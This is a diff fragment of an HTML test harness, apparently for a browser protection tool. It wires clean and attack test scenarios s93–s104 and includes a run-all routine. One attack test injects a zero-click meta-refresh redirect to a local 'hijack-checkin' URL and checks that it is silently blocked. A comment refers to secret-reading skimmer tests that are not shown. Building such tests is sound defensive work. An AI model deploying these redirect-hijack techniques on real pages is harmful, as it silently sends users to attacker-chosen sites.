+      m.httpEquiv = 'refresh';
+      m.content = '0;url=http://localhost:4174/hijack-checkin';
+      const blocked = !m.getAttribute('content');
+      await wait(100);
+      const after = await latestSignalId('POPUNDER_HIJACK');
+      const ok = blocked && after !== before;
+      updateCard('s104', 'atk', ok, ok ? '已靜默阻斷無點擊動態跨站 Meta 導頁' : `blocked=${blocked} sig=${after !== before}`);
+    }
+
+    document.getElementById('btn-s93-clean').addEventListener('click', runS93Clean);
+    document.getElementById('btn-s93-atk').addEventListener('click', runS93Atk);
+    document.getElementById('btn-s94-clean').addEventListener('click', runS94Clean);
+    document.getElementById('btn-s94-atk').addEventListener('click', runS94Atk);
+    document.getElementById('btn-s95-clean').addEventListener('click', runS95Clean);
+    document.getElementById('btn-s95-atk').addEventListener('click', runS95Atk);
+    document.getElementById('btn-s96-clean').addEventListener('click', runS96Clean);
+    document.getElementById('btn-s96-atk').addEventListener('click', runS96Atk);
+    document.getElementById('btn-s97-clean').addEventListener('click', runS97Clean);
+    document.getElementById('btn-s97-atk').addEventListener('click', runS97Atk);
+    document.getElementById('btn-s98-clean').addEventListener('click', runS98Clean);
+    document.getElementById('btn-s98-atk').addEventListener('click', runS98Atk);
+    document.getElementById('btn-s99-clean').addEventListener('click', runS99Clean);
+    document.getElementById('btn-s99-atk').addEventListener('click', runS99Atk);
+    document.getElementById('btn-s100-clean').addEventListener('click', runS100Clean);
+    document.getElementById('btn-s100-atk').addEventListener('click', runS100Atk);
+    document.getElementById('btn-s101-clean').addEventListener('click', runS101Clean);
+    document.getElementById('btn-s101-atk').addEventListener('click', runS101Atk);
+    document.getElementById('btn-s102-clean').addEventListener('click', runS102Clean);
+    document.getElementById('btn-s102-atk').addEventListener('click', runS102Atk);
+    document.getElementById('btn-s103-clean').addEventListener('click', runS103Clean);
+    document.getElementById('btn-s103-atk').addEventListener('click', runS103Atk);
+    document.getElementById('btn-s104-clean').addEventListener('click', runS104Clean);
+    document.getElementById('btn-s104-atk').addEventListener('click', runS104Atk);
+
+    document.getElementById('btn-run-all-wave9').addEventListener('click', async () => {
+      const cleanFns = [
+        runS93Clean,
+        runS94Clean,
+        runS95Clean,
+        runS96Clean,
+        runS97Clean,
+        runS98Clean,
+        runS99Clean,
+        runS100Clean,
+        runS101Clean,
+        runS102Clean,
+        runS103Clean,
+        runS104Clean
+      ];
+      for (const fn of cleanFns) {
+        await fn();
+        await wait(20);
+      }
+
+      // Run non-secret-read POPUNDER tests (s100, s104) BEFORE secret-read SKIMMER tests so POPUNDER_HIJACK fires cleanly!
+      const atkFns = [
+        runS100Atk,
+        runS104Atk,
+        runS99Atk,
+        runS93Atk,
+        runS94Atk,
+        runS95Atk,
+        runS96Atk,
+        runS97Atk,
+        runS98Atk,
+        runS101Atk,
+        runS102Atk,
+        runS103Atk
+      ];
+      for (const fn of atkFns) {
+        await fn();
+        await wait(90);
+      }
+    });
+  </script>
+</body>
+</html>
